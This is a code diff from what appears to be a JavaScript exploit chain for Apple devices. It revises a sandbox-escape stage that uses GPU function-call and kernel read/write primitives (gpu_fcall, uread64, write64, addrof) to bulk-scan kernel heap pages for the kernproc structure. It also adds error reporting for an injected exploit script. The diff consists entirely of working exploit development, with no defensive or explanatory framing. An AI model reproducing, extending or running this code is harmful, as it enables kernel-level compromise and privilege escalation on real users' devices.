@@ -6367,7 +6367,8 @@
     LOG("[SBX] verification failed, fd=" + test_fd);
     return false;
   }
-  // Find our proc by scanning kernel memory for allproc → kernproc → walk to our proc
+  // Find our proc by scanning kernel memory for kernproc → walk to our proc
+  // v5: bulk page reads (1 GPU call per 4KB page instead of 17), GPU state recovery
   function find_our_proc() {
     let our_pid = gpu_fcall(func_resolve("getpid"));
     LOG(`[SBX] our pid = ${our_pid}`);
@@ -6378,75 +6379,109 @@
       return 0n;
     }
 
-    LOG(`[SBX] === find_our_proc v4 (kernel scan) ===`);
+    LOG(`[SBX] === find_our_proc v5 (bulk page scan) ===`);
     LOG(`[SBX] kernel_base = ${kernel_base.hex()}`);
 
-    // Helper: verify a candidate kernel address looks like kernproc (PID=0, comm="kernel")
-    function verify_kernproc(addr) {
-      try {
-        let pid = uread32(addr + 0x60n);
-        if (pid != 0n) return false;
-        let comm = "";
-        for (let ci = 0n; ci < 8n; ci++) {
-          let c = uread8(addr + 0x268n + ci);
-          if (!c) break;
-          comm += String.fromCharCode(c);
-        }
-        return comm === "kernel";
-      } catch(e) { return false; }
-    }
+    // Bulk page read strategy: copy 4KB kernel page directly into fast_scratchpad
+    // (GPU address mapped to our shared ArrayBuffer at scratchpad_off).
+    // After gpu_fcall(memcpy), page data is readable via fast_scratchpad_u64/u8
+    // with ZERO additional GPU calls. This reduces per-page cost from ~17 GPU calls to 1.
+    let page_size = 0x1000n;
 
-    let kernproc_addr = 0n;
-    let scan_start = Date.now();
-
-    // Enable GPU read timeout for safe kernel scanning (100ms per spin-wait)
-    // If a page is unmapped in GPU IOMMU, the GPU hangs. Timeout lets us skip it.
-    gpu_read_timeout_ms = 100;
-    gpu_read_timed_out = false;
-
-    // Scan kernel heap for kernproc directly
+    // Scan kernel heap for kernproc
     // kernproc: PID=0 at offset 0x60, comm="kernel" at offset 0x268
     let heap_start = 0xFFFFFFF080000000n;
     let heap_end = kernel_base;
+    let kernproc_addr = 0n;
     let pages_scanned = 0;
     let candidates = 0;
     let timeouts = 0;
+    let scan_start = Date.now();
 
-    LOG(`[SBX] Scanning kernel heap ${heap_start.hex()}..${heap_end.hex()} for kernproc (timeout=100ms)...`);
+    // Enable GPU read timeout: 200ms per spin-wait
+    // If GPU IOMMU can't access the page, GPU hangs. Timeout lets us skip it.
+    gpu_read_timeout_ms = 200;
+    gpu_read_timed_out = false;
+
+    LOG(`[SBX] Scanning kernel heap ${heap_start.hex()}..${heap_end.hex()} (${((heap_end - heap_start) >> 20n)}MB), timeout=200ms/page...`);
     for (let page = heap_start; page < heap_end; page += 0x1000n) {
       pages_scanned++;
-      if ((pages_scanned & 0xFFF) === 0) {
-        let mb = ((page - heap_start) >> 20n);
-        LOG(`[SBX]   heap scan: ${mb}MB / ~${((heap_end - heap_start) >> 20n)}MB, ${candidates} cands, ${timeouts} timeouts`);
+
+      // Diagnostic: per-page log for first 8 pages
+      if (pages_scanned <= 8) {
+        LOG(`[SBX]   [page ${pages_scanned}] reading ${page.hex()}...`);
       }
-      // Quick readability test with timeout — skip unmapped pages
+
+      // Bulk read: single GPU memcpy of 4KB into fast_scratchpad
+      // fast_scratchpad is mapped to our ArrayBuffer at scratchpad_off —
+      // after this call, page data is directly readable via fast_scratchpad_u64/u8
       gpu_read_timed_out = false;
-      uread64(page);
-      if (gpu_read_timed_out) { timeouts++; continue; }
-      // Check PID at 0x100-byte intervals (covers all 16-byte-aligned struct starts)
+      gpu_fcall(func_resolve("memcpy"), fast_scratchpad, page, page_size);
+      if (gpu_read_timed_out) {
+        timeouts++;
+        // GPU state recovery: skip next GPU call to let GPU finish old command
+        // The timed-out memcpy may still be in GPU pipeline
+        gpu_read_timed_out = false;
+        if (pages_scanned <= 8) {
+          LOG(`[SBX]   [page ${pages_scanned}] TIMEOUT (unmapped), skipping`);
+        }
+        continue;
+      }
+
+      // Quick zero-page check: read directly from ArrayBuffer (no GPU call!)
+      // After gpu_fcall(memcpy) wrote page data to fast_scratchpad, it's in our
+      // shared ArrayBuffer at the scratchpad offset — accessible via fast_scratchpad_u8/u64
+      let first_nonzero = false;
+      for (let wi = 0; wi < 512; wi++) {
+        if (fast_scratchpad_u64[wi] !== 0n) { first_nonzero = true; break; }
+      }
+      if (!first_nonzero) {
+        if (pages_scanned <= 8) LOG(`[SBX]   [page ${pages_scanned}] all-zero, skip`);
+        continue;
+      }
+
+      // Scan page for PID=0 candidates at 0x100-byte intervals
+      // All reads from local ArrayBuffer — zero GPU calls per candidate!
       for (let off = 0x60n; off < 0x1000n; off += 0x100n) {
-        let pid_addr = page + off;
-        gpu_read_timed_out = false;
-        let pid = uread32(pid_addr);
-        if (gpu_read_timed_out) break; // page partially unmapped, skip rest
-        if (pid != 0n) continue;
+        // Read PID (u32 at struct+0x60) from local buffer
+        let pid = Number(fast_scratchpad_u64[Number(off) >> 3] & 0xFFFFFFFFn);
+        if (pid !== 0) continue;
+
         candidates++;
-        let base = pid_addr - 0x60n;
-        gpu_read_timed_out = false;
-        if (verify_kernproc(base)) {
+        let base = page + off - 0x60n;
+
+        // Verify kernproc: check comm field at offset 0x268 = "kernel"
+        // comm is at struct_base + 0x268. Since base = page + off - 0x60,
+        // comm in buffer is at off + 0x208 (i.e. off - 0x60 + 0x268)
+        let comm_buf_off = Number(off) + 0x208;
+        if (comm_buf_off + 8 > 0x1000) continue; // comm crosses page boundary
+
+        let comm_val = fast_scratchpad_u64[comm_buf_off >> 3];
+        // "kernel\0\0" as little-endian u64 = 0x00006C656E72656B
+        if (comm_val === 0x00006C656E72656Bn) {
           kernproc_addr = base;
-          LOG(`[SBX] >>> FOUND kernproc at ${base.hex()} (${pages_scanned} pages, ${candidates} candidates)`);
+          LOG(`[SBX] >>> FOUND kernproc at ${base.hex()} (page ${pages_scanned}, candidate #${candidates})`);
           break;
         }
       }
-      if (kernproc_addr != 0n) break;
+      if (kernproc_addr !== 0n) break;
+
+      // Progress: every 16384 pages (~64MB)
+      if ((pages_scanned & 0x3FFF) === 0) {
+        let mb = ((page - heap_start) >> 20n);
+        let total_mb = ((heap_end - heap_start) >> 20n);
+        let scan_ms = Date.now() - scan_start;
+        LOG(`[SBX]   scan: ${mb}MB / ${total_mb}MB (${pages_scanned} pages), ${candidates} cands, ${timeouts} timeouts, ${scan_ms}ms`);
+      }
     }
+
     // Disable timeout, restore normal GPU operation
     gpu_read_timeout_ms = 0;
+    gpu_read_timed_out = false;
     let scan_ms = Date.now() - scan_start;
     LOG(`[SBX] Heap scan done: ${pages_scanned} pages, ${candidates} cands, ${timeouts} timeouts, kernproc=${kernproc_addr.hex()}, ${scan_ms}ms`);
 
-    if (kernproc_addr == 0n) {
+    if (kernproc_addr === 0n) {
       LOG(`[SBX] kernproc not found in any scan, returning 0`);
       return 0n;
     }
@@ -7793,15 +7828,27 @@
       var _be = uread64(addrof(func_offsets_array) + 0x10n);
       write64(_be + 0x3F00n, 0x4545454545454545n); // "EEEE"
       var _err_str = String(e);
-      if (_err_str.length > 0) {
-        write64(_be + 0x3F08n, BigInt(_err_str.charCodeAt(0)));
+      for (var _si = 0; _si < 2; _si++) {
+        var _chunk = 0n;
+        for (var _ci = 0; _ci < 8 && _si * 8 + _ci < _err_str.length; _ci++) {
+          _chunk |= BigInt(_err_str.charCodeAt(_si * 8 + _ci)) << BigInt(_ci * 8);
+        }
+        if (_chunk !== 0n) write64(_be + 0x3F10n + BigInt(_si) * 8n, _chunk);
       }
-      // Also try read64 to check if basic primitives work
-      var _first = read64(_be);
-      write64(_be + 0x3F10n, _first);
     } catch(e2) {
       // Catastrophic - can't even write error marker
     }
+    // Read fcall_init intermediate markers from 0x3F80+ (not overwritten by pe_diag)
+    try {
+      var _fci = uread64(_be + 0x3F80n);
+      var _fcii = uread64(_be + 0x3F88n);
+      var _fciii = uread64(_be + 0x3F90n);
+      var _fciv = uread64(_be + 0x3F98n);
+      write64(_be + 0x3F20n, _fci);
+      write64(_be + 0x3F28n, _fcii);
+      write64(_be + 0x3F30n, _fciii);
+      write64(_be + 0x3F38n, _fciv);
+    } catch(e3) {}
   }
 })();`;
     let pe_diag_cfstr = mpd_create_cfstring(pe_diag_script);
@@ -7811,19 +7858,31 @@
       LOG("[MPD] pe_diag evaluated");
       // Read back the diagnostic markers written by the script
       let diag_marker0 = mpd_read64(new_func_offsets_buffer + 0x3F00n);
-      let diag_marker1 = mpd_read64(new_func_offsets_buffer + 0x3F08n);
-      let diag_marker2 = mpd_read64(new_func_offsets_buffer + 0x3F10n);
-      LOG(`[MPD] pe_diag markers: [0x3F00]=${diag_marker0.hex()} [0x3F08]=${diag_marker1.hex()} [0x3F10]=${diag_marker2.hex()}`);
+      let diag_chunk0 = mpd_read64(new_func_offsets_buffer + 0x3F08n);
+      let diag_chunk1 = mpd_read64(new_func_offsets_buffer + 0x3F10n);
+      let diag_chunk2 = mpd_read64(new_func_offsets_buffer + 0x3F18n);
+      LOG(`[MPD] pe_diag markers: [0x3F00]=${diag_marker0.hex()} [0x3F08]=${diag_chunk0.hex()} [0x3F10]=${diag_chunk1.hex()} [0x3F18]=${diag_chunk2.hex()}`);
+      // Decode error text from packed chars (up to 16 chars at 0x3F10-0x3F1F)
+      let err_text = "";
+      for (let _si = 0; _si < 2; _si++) {
+        let _chunk = _si === 0 ? diag_chunk1 : diag_chunk2;
+        for (let _ci = 0; _ci < 8; _ci++) {
+          let _ch = Number((_chunk >> BigInt(_ci * 8)) & 0xFFn);
+          if (_ch >= 0x20 && _ch < 0x7F) err_text += String.fromCharCode(_ch);
+        }
+      }
+      if (err_text.length > 0) LOG(`[MPD] pe_diag error text: "${err_text}"`);
+      // Read fcall_init intermediate markers (copied by pe_diag to 0x3F20-0x3F38)
+      let fc_a = mpd_read64(new_func_offsets_buffer + 0x3F20n);
+      let fc_b = mpd_read64(new_func_offsets_buffer + 0x3F28n);
+      let fc_c = mpd_read64(new_func_offsets_buffer + 0x3F30n);
+      let fc_d = mpd_read64(new_func_offsets_buffer + 0x3F38n);
+      LOG(`[MPD] fcall_init markers: AAAA=${fc_a.hex()} BBBB=${fc_b.hex()} CCCC=${fc_c.hex()} DDDD=${fc_d.hex()}`);
       if (diag_marker0 == 0x444941475f4f4b6en) {
         LOG("[MPD] pe_diag: DIAG_OK - fcall_init + func_resolve + write64 all OK");
-      } else if (diag_marker0 == 0x3030303030303030n) {
-        LOG("[MPD] pe_diag: IIFE entered but fcall_init FAILED or threw");
-      } else if (diag_marker0 == 0x4545454545454545n) {
-        LOG("[MPD] pe_diag: EXCEPTION caught, 0x3F08=err_char, 0x3F10=read64_test");
       } else {
-        LOG("[MPD] pe_diag: unknown marker");
-        let first_val = mpd_read64(new_func_offsets_buffer);
-        LOG(`[MPD] pe_diag: func_offsets_buffer[0]=${first_val.hex()}`);
+        LOG(`[MPD] pe_diag FAILED - ABORTING pe_main evaluation. marker=${diag_marker0.hex()} err="${err_text}"`);
+        return;
       }
     } catch(e) {
       LOG("[MPD] pe_diag evaluation threw: " + e);
